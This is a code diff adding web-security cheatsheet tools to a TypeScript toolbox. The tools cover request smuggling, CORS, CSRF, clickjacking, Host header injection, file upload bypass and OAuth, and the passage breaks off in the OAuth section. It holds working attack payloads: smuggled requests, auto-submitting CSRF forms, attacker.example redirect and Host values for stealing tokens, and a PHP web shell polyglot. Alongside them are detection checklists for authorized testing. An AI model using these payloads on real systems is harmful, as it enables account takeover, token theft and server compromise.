@@ -3787,4 +3787,1312 @@ export const securityTools: Tool[] = [
             });
         }, { label: 'Prototype Pollution' }),
     },
+
+    // =================HTTP REQUEST SMUGGLING=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'http-request-smuggling-cheatsheet',
+        name: 'HTTP Request Smuggling Cheatsheet',
+        description: 'CL.TE, TE.CL, TE.TE and HTTP/2 request smuggling probes (for authorized testing)',
+        category: 'security',
+        keywords: ['http', 'request', 'smuggling', 'clte', 'tecl', 'desync', 'h2', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'technique',
+                type: 'select',
+                label: 'Technique',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Techniques', value: 'all' },
+                    { label: 'CL.TE', value: 'clte' },
+                    { label: 'TE.CL', value: 'tecl' },
+                    { label: 'TE.TE Obfuscation', value: 'tete' },
+                    { label: 'HTTP/2 Downgrade', value: 'h2' },
+                    { label: 'Detection', value: 'detection' },
+                    { label: 'Tools', value: 'tools' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const technique = S(inputs.technique, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                clte: {
+                    title: 'CL.TE',
+                    items: [
+                        'POST / HTTP/1.1\nHost: target.example\nContent-Length: 13\nTransfer-Encoding: chunked\n\n0\n\nSMUGGLED',
+                        'POST / HTTP/1.1\nHost: target.example\nContent-Length: 6\nTransfer-Encoding: chunked\n\n0\n\nG',
+                        'POST / HTTP/1.1\nHost: target.example\nContent-Length: 13\nTransfer-Encoding: chunked\n\n0\n\nGET /admin HTTP/1.1\nHost: target.example\n\n',
+                        'POST / HTTP/1.1\nHost: target.example\nContent-Length: 30\nTransfer-Encoding: chunked\n\n0\n\nGET /404 HTTP/1.1\nX: X',
+                        'Front end uses Content-Length, back end uses Transfer-Encoding',
+                        'Send a benign request first, then the smuggled prefix',
+                    ],
+                },
+                tecl: {
+                    title: 'TE.CL',
+                    items: [
+                        'POST / HTTP/1.1\nHost: target.example\nContent-Length: 3\nTransfer-Encoding: chunked\n\n8\nSMUGGLED\n0\n\n',
+                        'POST / HTTP/1.1\nHost: target.example\nContent-Length: 4\nTransfer-Encoding: chunked\n\n5c\nGPOST / HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 15\n\nx=1\n0\n\n',
+                        'POST / HTTP/1.1\nHost: target.example\nContent-Length: 6\nTransfer-Encoding: chunked\n\n0\n\nG',
+                        'Front end uses Transfer-Encoding, back end uses Content-Length',
+                        'Keep the chunk size larger than the declared Content-Length',
+                    ],
+                },
+                tete: {
+                    title: 'TE.TE Obfuscation',
+                    items: [
+                        'Transfer-Encoding: chunked\nTransfer-Encoding: x',
+                        'Transfer-Encoding: chunked\nTransfer-Encoding: identity',
+                        'Transfer-Encoding : chunked',
+                        'Transfer-Encoding:\tchunked',
+                        'Transfer-Encoding: xchunked',
+                        'Transfer-Encoding: chunked\r\nTransfer-encoding: cow',
+                        'Transfer-Encoding: chunked\r\nX: X',
+                        'X: X\r\nTransfer-Encoding: chunked',
+                        'Transfer-Encoding: chunked\r\nContent-Length: 3',
+                        'Transfer-Encoding: identity\r\nTransfer-Encoding: chunked',
+                    ],
+                },
+                h2: {
+                    title: 'HTTP/2 Downgrade',
+                    items: [
+                        'H2.CL: send content-length: 0 with a request body',
+                        'H2.TE: transfer-encoding: chunked accepted on an h2c downgrade',
+                        'CRLF in a header value: foo: bar\\r\\nTransfer-Encoding: chunked',
+                        'CRLF in :path or :authority pseudo-header',
+                        'Duplicate :path or :method pseudo-headers',
+                        'Content-Length mismatch across H2 and HTTP/1.1',
+                        'h2c upgrade with a smuggled HTTP/1.1 body',
+                        'Header name with a trailing space: Transfer-Encoding : chunked',
+                        'Connection-specific headers forwarded on downgrade',
+                        'Test with h2cSmuggler and Burp HTTP Request Smuggler',
+                    ],
+                },
+                detection: {
+                    title: 'Detection',
+                    items: [
+                        'Send a CL.TE probe and measure response time (classic 5–10s delay)',
+                        'Compare front-end and back-end parsing with a harmless marker',
+                        'Use unique canary strings to see which request consumes them',
+                        'Test Connection: keep-alive and Connection: close',
+                        'Check for differing 400/501 responses between edge and origin',
+                        'Try both HTTP/1.1 and HTTP/2, then force a downgrade',
+                        'Vary whitespace, casing and duplicate headers between probes',
+                        'Avoid affecting other users; use a dedicated test host',
+                    ],
+                },
+                tools: {
+                    title: 'Tools',
+                    items: [
+                        'Burp Suite HTTP Request Smuggler',
+                        'smuggler.py',
+                        'h2cSmuggler',
+                        'HTTP/2 smuggling research by James Kettle',
+                        'Param Miner (header discovery)',
+                        'Turbo Intruder for timing probes',
+                    ],
+                },
+            };
+
+            const techniqueLabels: Record<string, string> = {
+                all: 'All Techniques',
+                clte: 'CL.TE',
+                tecl: 'TE.CL',
+                tete: 'TE.TE Obfuscation',
+                h2: 'HTTP/2 Downgrade',
+                detection: 'Detection',
+                tools: 'Tools',
+            };
+
+            const selected: CheatsheetSection[] = technique === 'all'
+                ? Object.values(sections)
+                : [sections[technique]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('HTTP Request Smuggling Cheatsheet', selected, {
+                context: [{ label: 'Technique', value: techniqueLabels[technique] ?? technique }],
+            });
+        }, { label: 'HTTP Request Smuggling' }),
+    },
+
+    // =================CORS MISCONFIGURATION=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'cors-misconfiguration-cheatsheet',
+        name: 'CORS Misconfiguration Cheatsheet',
+        description: 'Cross-origin resource sharing misconfiguration payloads and checks (for authorized testing)',
+        category: 'security',
+        keywords: ['cors', 'cross-origin', 'access-control', 'origin', 'credentials', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Origin Reflection', value: 'origin' },
+                    { label: 'Null Origin', value: 'nullOrigin' },
+                    { label: 'Subdomain / Suffix', value: 'subdomain' },
+                    { label: 'Regex Bypass', value: 'regex' },
+                    { label: 'Credentials & Wildcard', value: 'credentials' },
+                    { label: 'Preflight', value: 'preflight' },
+                    { label: 'Detection', value: 'detection' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                origin: {
+                    title: 'Arbitrary Origin Reflection',
+                    items: [
+                        'Origin: https://attacker.example',
+                        'Origin: https://attacker.example:443',
+                        'Origin: http://attacker.example',
+                        'Origin: https://attacker.example/',
+                        'Origin: https://attacker.example?x=1',
+                        'Access-Control-Allow-Origin: https://attacker.example',
+                        'Access-Control-Allow-Credentials: true',
+                    ],
+                },
+                nullOrigin: {
+                    title: 'Null Origin',
+                    items: [
+                        'Origin: null',
+                        'Origin: null\nCookie: session=...',
+                        '<iframe sandbox srcdoc="<script>fetch(...)</script>"></iframe>',
+                        'data:text/html,<script>fetch(...)</script>',
+                        'Access-Control-Allow-Origin: null',
+                    ],
+                },
+                subdomain: {
+                    title: 'Subdomain / Suffix Tricks',
+                    items: [
+                        'Origin: https://target.example.attacker.example',
+                        'Origin: https://attacker.example.target.example',
+                        'Origin: https://sub.target.example',
+                        'Origin: https://target.example.evil',
+                        'Origin: https://target.example%60.attacker.example',
+                        'Origin: https://target.example.attacker.example:443',
+                        'Origin: https://target.example%2eattacker.example',
+                        'Origin: https://target.example#@attacker.example',
+                    ],
+                },
+                regex: {
+                    title: 'Regex Bypass',
+                    items: [
+                        'Origin: https://target.example.attacker.example',
+                        'Origin: https://attacker.example/?target.example',
+                        'Origin: https://target.example%00.attacker.example',
+                        'Origin: https://target.example:443@attacker.example',
+                        'Origin: https://attacker.example\\target.example',
+                        'Origin: https://targetXexample',
+                        'Origin: https://target-example',
+                    ],
+                },
+                credentials: {
+                    title: 'Credentials & Wildcard',
+                    items: [
+                        'Access-Control-Allow-Origin: *\nAccess-Control-Allow-Credentials: true',
+                        'Access-Control-Allow-Origin: https://attacker.example\nAccess-Control-Allow-Credentials: true',
+                        'Access-Control-Allow-Origin: null\nAccess-Control-Allow-Credentials: true',
+                        'Access-Control-Allow-Headers: *',
+                        'Access-Control-Expose-Headers: *',
+                        'Access-Control-Max-Age: 86400',
+                        'Missing Vary: Origin',
+                    ],
+                },
+                preflight: {
+                    title: 'Preflight',
+                    items: [
+                        'OPTIONS /api/account HTTP/1.1\nOrigin: https://attacker.example\nAccess-Control-Request-Method: PUT\nAccess-Control-Request-Headers: authorization',
+                        'OPTIONS with a disallowed method to see if it is still allowed',
+                        'Preflight cache poisoning via Access-Control-Max-Age',
+                        'Simple request with text/plain to skip preflight',
+                    ],
+                },
+                detection: {
+                    title: 'Detection & Checklist',
+                    items: [
+                        'Check Access-Control-Allow-Origin reflection for an arbitrary Origin',
+                        'Check Access-Control-Allow-Credentials: true',
+                        'Check whether null is accepted',
+                        'Check whether any subdomain is trusted',
+                        'Check regex anchoring and escaping',
+                        'Check Vary: Origin on cached responses',
+                        'Check sensitive endpoints: profile, tokens, email change',
+                        'Check CORS on error responses and redirects',
+                        'Use a second browser profile to confirm cross-origin reads',
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                origin: 'Origin Reflection',
+                nullOrigin: 'Null Origin',
+                subdomain: 'Subdomain / Suffix',
+                regex: 'Regex Bypass',
+                credentials: 'Credentials & Wildcard',
+                preflight: 'Preflight',
+                detection: 'Detection',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('CORS Misconfiguration Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'CORS Misconfiguration' }),
+    },
+
+    // =================CSRF=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'csrf-cheatsheet',
+        name: 'CSRF Cheatsheet',
+        description: 'Cross-site request forgery payloads and token/SameSite bypass checks (for authorized testing)',
+        category: 'security',
+        keywords: ['csrf', 'xsrf', 'cross-site', 'request', 'forgery', 'samesite', 'token', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'HTML Form', value: 'form' },
+                    { label: 'GET / Resource', value: 'get' },
+                    { label: 'JSON / Method Override', value: 'json' },
+                    { label: 'Token Bypass', value: 'token' },
+                    { label: 'SameSite Bypass', value: 'samesite' },
+                    { label: 'Detection', value: 'detection' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                form: {
+                    title: 'HTML Form',
+                    items: [
+                        '<form action="https://target.example/account/email" method="POST"><input name="email" value="attacker@example.com"></form><script>document.forms[0].submit()</script>',
+                        '<form action="https://target.example/account/password" method="POST"><input name="password" value="P@ssw0rd"></form>',
+                        '<form action="https://target.example/admin" method="POST" target="hidden"><iframe name="hidden"></iframe></form>',
+                        'Auto-submit with onload: <body onload="document.forms[0].submit()">',
+                    ],
+                },
+                get: {
+                    title: 'GET / Resource',
+                    items: [
+                        '<img src="https://target.example/account/delete?id=1">',
+                        '<iframe src="https://target.example/account/delete?id=1"></iframe>',
+                        '<link rel="stylesheet" href="https://target.example/account/delete?id=1">',
+                        '<script src="https://target.example/account/delete?id=1"></script>',
+                        '<a href="https://target.example/account/delete?id=1">Click</a>',
+                    ],
+                },
+                json: {
+                    title: 'JSON / Method Override',
+                    items: [
+                        "fetch('https://target.example/api/account', {method:'POST', mode:'no-cors', headers:{'Content-Type':'text/plain'}, body:'{\"email\":\"attacker@example.com\"}'})",
+                        "fetch('https://target.example/api/account', {method:'POST', credentials:'include', headers:{'Content-Type':'application/json'}, body:'{\"email\":\"attacker@example.com\"}'})",
+                        `<form action="https://target.example/api/account" method="POST" enctype="text/plain"><input name='{"email":"attacker@example.com","x":"' value='"}'>`,
+                        'Method override: _method=DELETE',
+                        'X-HTTP-Method-Override: DELETE',
+                    ],
+                },
+                token: {
+                    title: 'Token Bypass',
+                    items: [
+                        'Remove the CSRF token parameter entirely',
+                        'Send an empty token',
+                        'Reuse a token from another session',
+                        'Reuse a token after logout/login',
+                        'Use a token that is not tied to the user',
+                        'Use a predictable or sequential token',
+                        'Double-submit cookie without a signature',
+                        'Change the token after validation (race condition)',
+                        'Put the token in a header but not in the body',
+                        'Use a token from a different content type',
+                    ],
+                },
+                samesite: {
+                    title: 'SameSite Bypass',
+                    items: [
+                        'SameSite=Lax allows top-level GET navigations',
+                        'SameSite=None without Secure',
+                        'Lax+POST two-minute window in older Chromium',
+                        'Cross-site request from a sibling subdomain',
+                        'Client-side redirect after a top-level navigation',
+                        'window.open + document.write',
+                        'Form target to a new window',
+                    ],
+                },
+                detection: {
+                    title: 'Detection & Checklist',
+                    items: [
+                        'Check whether state-changing requests require a token',
+                        'Check whether the token is tied to the session',
+                        'Check SameSite cookie attributes',
+                        'Check Origin and Referer validation',
+                        'Check GET, POST, PUT, PATCH and DELETE',
+                        'Check JSON, form, multipart and text/plain parsers',
+                        'Check logout, email change, password change, MFA and API keys',
+                        'Verify with two accounts and a cross-site test page',
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                form: 'HTML Form',
+                get: 'GET / Resource',
+                json: 'JSON / Method Override',
+                token: 'Token Bypass',
+                samesite: 'SameSite Bypass',
+                detection: 'Detection',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('CSRF Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'CSRF' }),
+    },
+
+    // =================CLICKJACKING=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'clickjacking-cheatsheet',
+        name: 'Clickjacking Cheatsheet',
+        description: 'Clickjacking overlays, frame busting bypasses and header checks (for authorized testing)',
+        category: 'security',
+        keywords: ['clickjacking', 'ui', 'redress', 'iframe', 'frame', 'x-frame-options', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Overlay', value: 'overlay' },
+                    { label: 'Transparent', value: 'transparent' },
+                    { label: 'Double Framing', value: 'double' },
+                    { label: 'Frame Busting Bypass', value: 'bypass' },
+                    { label: 'Detection', value: 'detection' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                overlay: {
+                    title: 'Overlay',
+                    items: [
+                        '<style>iframe{position:absolute;top:0;left:0;width:100%;height:100%;z-index:2}button{position:absolute;top:420px;left:300px;z-index:1}</style><iframe src="https://target.example/account"></iframe><button>Claim prize</button>',
+                        '<div style="position:relative"><iframe src="https://target.example/account" style="opacity:0.5"></iframe><button style="position:absolute;top:0;left:0">Click</button></div>',
+                        '<iframe src="https://target.example/account" width="100%" height="100%" style="border:0"></iframe>',
+                    ],
+                },
+                transparent: {
+                    title: 'Transparent',
+                    items: [
+                        'opacity:0.0001 on the iframe',
+                        'filter:alpha(opacity=0) for old IE',
+                        'pointer-events:none on the iframe and a clickable overlay',
+                        'clip-path to hide the iframe edges',
+                        'mix-blend-mode:multiply with a transparent overlay',
+                    ],
+                },
+                double: {
+                    title: 'Double Framing',
+                    items: [
+                        'Nest a same-origin iframe inside a cross-origin iframe',
+                        'Frame the target from a page on an allowed origin',
+                        'Use X-Frame-Options: SAMEORIGIN with a same-origin wrapper',
+                        'Use frame-ancestors with a permitted parent',
+                        'Chain two redirects to reach the target',
+                    ],
+                },
+                bypass: {
+                    title: 'Frame Busting Bypass',
+                    items: [
+                        'Frame busting via top !== self is bypassed with sandbox="allow-scripts"',
+                        'Frame busting via onbeforeunload is bypassed with sandbox',
+                        'Frame busting via X-Frame-Options is bypassed if the header is missing',
+                        'Frame busting via CSP frame-ancestors is bypassed if the directive is absent',
+                        'Use a nested iframe to defeat naive frame busting',
+                        'Use a 204 response to keep the parent frame',
+                        'Use window.open and then document.write',
+                    ],
+                },
+                detection: {
+                    title: 'Detection & Headers',
+                    items: [
+                        'Check X-Frame-Options: DENY or SAMEORIGIN',
+                        'Check Content-Security-Policy: frame-ancestors',
+                        'Check whether the page can be framed from a different origin',
+                        'Check whether frame busting relies on JavaScript only',
+                        'Check whether sensitive actions have confirmation steps',
+                        'Test with the browser console: window.top !== window.self',
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                overlay: 'Overlay',
+                transparent: 'Transparent',
+                double: 'Double Framing',
+                bypass: 'Frame Busting Bypass',
+                detection: 'Detection',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('Clickjacking Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'Clickjacking' }),
+    },
+
+    // =================HOST HEADER INJECTION=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'host-header-injection-cheatsheet',
+        name: 'Host Header Injection Cheatsheet',
+        description: 'Host header, forwarded header, password-reset and cache poisoning payloads (for authorized testing)',
+        category: 'security',
+        keywords: ['host', 'header', 'injection', 'forwarded', 'password-reset', 'cache', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Direct Host', value: 'direct' },
+                    { label: 'Forwarded Headers', value: 'forwarded' },
+                    { label: 'Absolute URI / Duplicate', value: 'absolute' },
+                    { label: 'Password Reset', value: 'reset' },
+                    { label: 'Cache Poisoning', value: 'cache' },
+                    { label: 'Detection', value: 'detection' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                direct: {
+                    title: 'Direct Host',
+                    items: [
+                        'Host: attacker.example',
+                        'Host: attacker.example:443',
+                        'Host: target.example@attacker.example',
+                        'Host: target.example:443@attacker.example',
+                        'Host: target.example.attacker.example',
+                        'Host: attacker.example#target.example',
+                        'Host: target.example%00.attacker.example',
+                        'Host: target.example.',
+                        'Host: target.example:443',
+                        'Host: [::1]',
+                    ],
+                },
+                forwarded: {
+                    title: 'Forwarded Headers',
+                    items: [
+                        'X-Forwarded-Host: attacker.example',
+                        'X-Forwarded-Server: attacker.example',
+                        'X-Forwarded-For: attacker.example',
+                        'X-Real-IP: attacker.example',
+                        'X-Original-Host: attacker.example',
+                        'X-Host: attacker.example',
+                        'Forwarded: host=attacker.example',
+                        'Forwarded: for=127.0.0.1;host=attacker.example;proto=https',
+                        'X-Forwarded-Proto: https',
+                        'X-Original-URL: /admin',
+                        'X-Rewrite-URL: /admin',
+                    ],
+                },
+                absolute: {
+                    title: 'Absolute URI / Duplicate',
+                    items: [
+                        'GET https://attacker.example/ HTTP/1.1\nHost: target.example',
+                        'GET / HTTP/1.1\nHost: target.example\nHost: attacker.example',
+                        'GET / HTTP/1.1\nHost: target.example\nX-Forwarded-Host: attacker.example',
+                        'CONNECT attacker.example:443 HTTP/1.1',
+                        'OPTIONS * HTTP/1.1',
+                    ],
+                },
+                reset: {
+                    title: 'Password Reset',
+                    items: [
+                        'Host: attacker.example with a password reset request',
+                        'X-Forwarded-Host: attacker.example with a password reset request',
+                        'Reset link points to https://attacker.example/reset?token=...',
+                        'Poison the reset cache with a forged Host',
+                        'Test registration, invites and email verification links',
+                    ],
+                },
+                cache: {
+                    title: 'Cache Poisoning',
+                    items: [
+                        'X-Forwarded-Host: attacker.example with a cacheable response',
+                        'Host: attacker.example on a cached redirect',
+                        'Cache key does not include Host or X-Forwarded-Host',
+                        'Poison a JavaScript or CSS URL with the forged host',
+                        'Check CDN and reverse-proxy cache rules',
+                    ],
+                },
+                detection: {
+                    title: 'Detection & Checklist',
+                    items: [
+                        'Compare absolute URLs in responses, emails and redirects',
+                        'Check server-side host allowlists and canonical redirects',
+                        'Check password reset, registration and invitation flows',
+                        'Check cache keys for Host and forwarded headers',
+                        'Check framework defaults for trusted hosts',
+                        'Test with an out-of-band host and a unique canary',
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                direct: 'Direct Host',
+                forwarded: 'Forwarded Headers',
+                absolute: 'Absolute URI / Duplicate',
+                reset: 'Password Reset',
+                cache: 'Cache Poisoning',
+                detection: 'Detection',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('Host Header Injection Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'Host Header Injection' }),
+    },
+
+    // =================FILE UPLOAD BYPASS=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'file-upload-bypass-cheatsheet',
+        name: 'File Upload Bypass Cheatsheet',
+        description: 'Extension, MIME, magic-byte, path and configuration bypasses for file uploads (for authorized testing)',
+        category: 'security',
+        keywords: ['file', 'upload', 'bypass', 'mime', 'extension', 'polyglot', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Extension', value: 'extension' },
+                    { label: 'MIME / Content-Type', value: 'mime' },
+                    { label: 'Magic Bytes / Polyglot', value: 'magic' },
+                    { label: 'Filename / Path', value: 'path' },
+                    { label: 'Config / Archive', value: 'config' },
+                    { label: 'Detection', value: 'detection' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                extension: {
+                    title: 'Extension Bypass',
+                    items: [
+                        'shell.php',
+                        'shell.php3',
+                        'shell.php4',
+                        'shell.php5',
+                        'shell.phtml',
+                        'shell.phar',
+                        'shell.pht',
+                        'shell.phps',
+                        'shell.pgif',
+                        'shell.inc',
+                        'shell.hphp',
+                        'shell.ctp',
+                        'shell.module',
+                        'shell.php.jpg',
+                        'shell.jpg.php',
+                        'shell.php%00.jpg',
+                        'shell.php.',
+                        'shell.php::$DATA',
+                        'shell.pHp',
+                        'shell.phP',
+                        'shell.php7',
+                        'shell.php8',
+                        'shell.shtml',
+                        'shell.asa',
+                        'shell.cer',
+                        'shell.aspx',
+                        'shell.ashx',
+                        'shell.asmx',
+                        'shell.jsp',
+                        'shell.jspx',
+                        'shell.jspf',
+                        'shell.war',
+                        'shell.rb',
+                        'shell.py',
+                        'shell.pl',
+                        'shell.cgi',
+                        'shell.sh',
+                    ],
+                },
+                mime: {
+                    title: 'MIME / Content-Type',
+                    items: [
+                        'Content-Type: image/jpeg',
+                        'Content-Type: image/png',
+                        'Content-Type: image/gif',
+                        'Content-Type: text/plain',
+                        'Content-Type: application/octet-stream',
+                        'Content-Type: multipart/form-data',
+                        'Content-Type: application/x-php',
+                        'Content-Type: text/html',
+                        'Content-Type: application/x-httpd-php',
+                        'Content-Type: application/x-php; charset=utf-8',
+                    ],
+                },
+                magic: {
+                    title: 'Magic Bytes / Polyglot',
+                    items: [
+                        'GIF89a; <?php system($_GET["c"]); ?>',
+                        '%PDF-1.4\n<?php system($_GET["c"]); ?>',
+                        'FF D8 FF (JPEG SOI) followed by PHP',
+                        'PK 03 04 (ZIP) with a PHP entry',
+                        'BM (BMP) followed by PHP',
+                        'RIFF....WEBP followed by PHP',
+                        '<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>',
+                        '<html><body><script>alert(1)</script></body></html>',
+                    ],
+                },
+                path: {
+                    title: 'Filename / Path',
+                    items: [
+                        '../../shell.php',
+                        '..%2f..%2fshell.php',
+                        '..%252f..%252fshell.php',
+                        '....//....//shell.php',
+                        '..\\..\\shell.php',
+                        '..%5c..%5cshell.php',
+                        '%2e%2e%2f%2e%2e%2fshell.php',
+                        'shell.php/.',
+                        'shell.php%00.jpg',
+                        'shell.php;.jpg',
+                        'shell.php%20',
+                        'shell.php.',
+                        'uploads/../../shell.php',
+                    ],
+                },
+                config: {
+                    title: 'Config / Archive',
+                    items: [
+                        '.htaccess: AddType application/x-httpd-php .jpg',
+                        '.htaccess: AddHandler application/x-httpd-php .jpg',
+                        '.user.ini: auto_prepend_file=shell.jpg',
+                        'web.config with a handler mapping for .jpg',
+                        'phar:///tmp/archive.phar/file.txt',
+                        'zip:///tmp/archive.zip#shell.php',
+                        'Compress a PHP file inside a ZIP and upload the ZIP',
+                    ],
+                },
+                detection: {
+                    title: 'Detection & Checklist',
+                    items: [
+                        'Check server-side extension allowlists, not blocklists',
+                        'Check MIME validation against file content',
+                        'Check magic-byte validation and image re-encoding',
+                        'Check filename normalization and path containment',
+                        'Check uploaded files are served from a non-executable origin',
+                        'Check .htaccess, .user.ini and web.config uploads',
+                        'Check archive extraction paths (zip slip)',
+                        'Check image parsers for polyglot content',
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                extension: 'Extension',
+                mime: 'MIME / Content-Type',
+                magic: 'Magic Bytes / Polyglot',
+                path: 'Filename / Path',
+                config: 'Config / Archive',
+                detection: 'Detection',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('File Upload Bypass Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'File Upload Bypass' }),
+    },
+
+    // =================OAUTH / OIDC=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'oauth-oidc-cheatsheet',
+        name: 'OAuth / OIDC Cheatsheet',
+        description: 'OAuth 2.0 and OpenID Connect misconfiguration payloads and checks (for authorized testing)',
+        category: 'security',
+        keywords: ['oauth', 'oidc', 'openid', 'redirect', 'pkce', 'jwt', 'token', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Redirect URI', value: 'redirect' },
+                    { label: 'State / CSRF', value: 'state' },
+                    { label: 'Token Leakage', value: 'token' },
+                    { label: 'Grant Type Abuse', value: 'grant' },
+                    { label: 'OIDC / JWT', value: 'oidc' },
+                    { label: 'Detection', value: 'detection' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                redirect: {
+                    title: 'Redirect URI Bypass',
+                    items: [
+                        'redirect_uri=https://attacker.example',
+                        'redirect_uri=https://target.example.attacker.example',
+                        'redirect_uri=https://attacker.example/target.example',
+                        'redirect_uri=https://target.example@attacker.example',
+                        'redirect_uri=https://target.example%2f@attacker.example',
+                        'redirect_uri=https://target.example/callback/../../attacker',
+                        'redirect_uri=https://target.example/callback?next=https://attacker.example',
+                        'redirect_uri=https://target.example/callback#https://attacker.example',
+                        'redirect_uri=https://target.example:443@attacker.example',
+                        'redirect_uri=//attacker.example',
+                        'redirect_uri=https://target.example%00.attacker.example',
+                        'redirect_uri=https://target.example/callback%0d%0aLocation:%20https://attacker.example',
+                    ],
+                },
+                state: {
+                    title: 'State / CSRF',
+                    items: [
+                        'Remove the state parameter',
+                        'Use a static state value',
+                        'Reuse a state value across sessions',
+                        'Use a state that is not tied to the session',
+                        'Use response_mode=form_post without CSRF protection',
+                        'Login CSRF: force the victim into the attacker account',
+                        'Account linking CSRF with a forged code',
+                    ],
+                },
+                token: {
+                    title: 'Token Leakage',
+                    items: [
+                        'Implicit flow: response_type=token',
+                        'Token exposed in the URL fragment',
+                        'Token leaked through the Referer header',
+                        'Token leaked in a redirect to an attacker origin',
+                        'Token in a page that loads third-party scripts',
+                        'Access token accepted from the query string',
+                        'Refresh token rotation not enforced',
+                    ],
+                },
+                grant: {
+                    title: 'Grant Type Abuse',
+                    items: [
+                        'grant_type=password',
+                        'grant_type=client_credentials',
+                        'response_type=code token',
+                        'PKCE downgrade: omit code_challenge',
+                        'PKCE bypass: reuse code_verifier',
+                        'Authorization code reuse',
+                        'Client secret in the front end',
+                        'Dynamic client registration abuse',
+                    ],
+                },
+                oidc: {
+                    title: 'OIDC / JWT',
+                    items: [
+                        'id_token with alg=none',
+                        'alg confusion: HS256 signed with the public key',
+                        'kid path traversal or injection',
+                        'jku or x5u pointing to an attacker-controlled URL',
+                        'iss not validated',
+                        'aud not validated',
+                        'nonce missing or not validated',
+                        'at_hash missing',
+                        'exp and iat not validated',
+                        'Mixed up issuer and subject',
+                    ],
+                },
+                detection: {
+                    title: 'Detection & Checklist',
+                    items: [
+                        'Check exact redirect URI matching, including scheme and port',
+                        'Check state entropy and session binding',
+                        'Check PKCE for public clients',
+                        'Check token storage and lifetime',
+                        'Check id_token signature, iss, aud, nonce and exp',
+                        'Check authorization code single use',
